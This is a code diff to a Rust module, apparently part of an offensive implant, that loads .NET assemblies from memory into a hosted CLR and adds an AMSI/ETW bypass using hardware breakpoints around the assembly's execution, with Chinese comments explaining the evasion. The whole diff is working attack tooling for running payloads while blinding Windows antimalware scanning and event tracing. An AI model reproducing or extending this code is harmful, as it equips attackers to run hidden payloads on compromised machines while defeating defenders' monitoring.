@@ -7,7 +7,10 @@
 #![allow(unsafe_code)]
 
 use std::ffi::c_void;
-use tracing::{error, info};
+use tracing::{error, info, warn};
+
+use crate::config::AmsiEtwMode;
+use crate::hwbp::HwbpSession;
 
 use super::appdomain::{
     create_appdomain, invoke_entry_point, load_assembly_into_domain, resolve_entry_point,
@@ -17,7 +20,8 @@ use super::runtime::{
     ensure_console, init_clr_host, to_wide,
 };
 use super::{
-    DOTNET_INFO_FAILED, DOTNET_INFO_FINISHED, DOTNET_INFO_NET_VERSION, DotnetCallback, DotnetResult,
+    DOTNET_INFO_FAILED, DOTNET_INFO_FINISHED, DOTNET_INFO_NET_VERSION, DOTNET_INFO_PATCHED,
+    DotnetCallback, DotnetResult,
 };
 
 // ── Named pipe creation ───────────────────────────────────────────────────────
@@ -263,18 +267,44 @@ unsafe fn build_method_args_safearray(
 /// 4. `_AppDomain::Load_3` → `_Assembly`
 /// 5. `_Assembly::EntryPoint` → `_MethodInfo`
 /// 6. Redirect stdout to named pipe
-/// 7. `_MethodInfo::Invoke_3(null, args)`
-/// 8. Restore stdout, read pipe output
+/// 7. 按配置在当前线程安装 AMSI / ETW 硬件断点（`hwbp` 模式）
+/// 8. `_MethodInfo::Invoke_3(null, args)`
+/// 9. 恢复调试寄存器、还原 stdout、读取管道输出
 pub(super) fn execute(
     pipe_name: &str,
     app_domain: &str,
     net_version: &str,
     assembly_data: &[u8],
     assembly_args: &str,
+    amsi_etw: AmsiEtwMode,
 ) -> DotnetResult {
     // SAFETY: All unsafe blocks perform Win32 FFI/COM vtable calls.
     // Each is documented with its safety rationale.
-    unsafe { execute_inner(pipe_name, app_domain, net_version, assembly_data, assembly_args) }
+    unsafe {
+        execute_inner(pipe_name, app_domain, net_version, assembly_data, assembly_args, amsi_etw)
+    }
+}
+
+/// 安装 AMSI / ETW 硬件断点，成功时补一条 `DOTNET_INFO_PATCHED` 回调。
+///
+/// 失败只记录警告并返回 `None`：绕过是增强项，不该让程序集执行失败。
+/// 非 `hwbp` 模式直接返回 `None`，完全不碰调试寄存器。
+fn install_hwbp(mode: AmsiEtwMode, callbacks: &mut Vec<DotnetCallback>) -> Option<HwbpSession> {
+    if mode != AmsiEtwMode::Hwbp {
+        return None;
+    }
+    match HwbpSession::install() {
+        Ok(session) => {
+            let targets = session.target_count();
+            info!(targets, "dotnet: AMSI/ETW 硬件断点已安装");
+            callbacks.push(DotnetCallback { info_id: DOTNET_INFO_PATCHED, payload: Vec::new() });
+            Some(session)
+        }
+        Err(error) => {
+            warn!(%error, "dotnet: AMSI/ETW 硬件断点安装失败，程序集继续执行");
+            None
+        }
+    }
 }
 
 unsafe fn execute_inner(
@@ -283,6 +313,7 @@ unsafe fn execute_inner(
     net_version: &str,
     assembly_data: &[u8],
     assembly_args: &str,
+    amsi_etw: AmsiEtwMode,
 ) -> DotnetResult {
     let mut session = ClrSession::new();
     let mut callbacks = Vec::new();
@@ -380,12 +411,26 @@ unsafe fn execute_inner(
     windows_sys::Win32::System::Console::SetStdHandle(STD_OUTPUT_HANDLE, session.pipe_write);
     session.stdout_redirected = true;
 
-    // ── 14: _MethodInfo::Invoke_3 ─────────────────────────────────────────────
+    // ── 14: 安装 AMSI / ETW 硬件断点（仅当前线程）────────────────────────────
+
+    // 放在 stdout 重定向之后、Invoke_3 之前：程序集运行期间的 AMSI 扫描与
+    // ETW 事件都会被 VEH 截获，执行结束立刻恢复，避免泄漏到线程池其它任务。
+    let mut hwbp = install_hwbp(amsi_etw, &mut callbacks);
+
+    // ── 15: _MethodInfo::Invoke_3 ─────────────────────────────────────────────
 
     let obj = super::runtime::Variant::empty(); // null 'this' for static Main
     let hr = invoke_entry_point(session.method_info, obj, session.method_args);
 
-    // ── 15: Restore stdout and read output ────────────────────────────────────
+    // 先恢复调试寄存器再读输出：读管道期间不应该还挂着断点。
+    if let Some(ref mut installed) = hwbp
+        && let Err(error) = installed.restore()
+    {
+        warn!(%error, "dotnet: 恢复 hwbp 调试寄存器失败");
+    }
+    drop(hwbp);
+
+    // ── 16: Restore stdout and read output ────────────────────────────────────
 
     windows_sys::Win32::System::Console::SetStdHandle(STD_OUTPUT_HANDLE, session.original_stdout);
     session.stdout_redirected = false;
